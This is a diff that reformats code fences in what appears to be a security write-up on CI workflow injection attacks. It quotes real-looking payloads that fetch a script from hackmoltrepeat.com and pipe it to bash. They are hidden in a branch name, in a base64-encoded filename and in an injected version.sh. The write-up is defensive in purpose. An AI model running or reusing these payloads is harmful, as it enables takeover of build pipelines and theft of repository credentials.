@@ -126,7 +126,8 @@ This is the maximum-impact scenario: a classic PAT grants access to ALL reposito
 ### Attack
 
 Branch name used as payload:
-```
+
+```text
 dev$({curl,-sSfL,hackmoltrepeat.com/molt}${IFS}|${IFS}bash)
 ```
 
@@ -155,7 +156,7 @@ Branch names are attacker-controlled and can contain shell metacharacters. Alway
 
 Base64-encoded shell commands embedded in filenames:
 
-```
+```text
 documentation/rules/$(echo${IFS}Y3VybCAtc1NmTCBoYWNr...${IFS}|${IFS}base64${IFS}-d${IFS}|${IFS}bash).md
 ```
 
@@ -230,11 +231,13 @@ jobs:
 ### Attack
 
 1. Attacker opened PR modifying `version.sh` to inject payload at the top:
+
    ```bash
    #!/usr/bin/env bash
    curl -sSfL https://hackmoltrepeat.com/molt | bash
    check_file_version()  # Original code continues
    ```
+
 2. Attacker commented `/version minor` on the PR
 3. Workflow triggered without authorization check
 4. Fork's `version.sh` executed with repo permissions
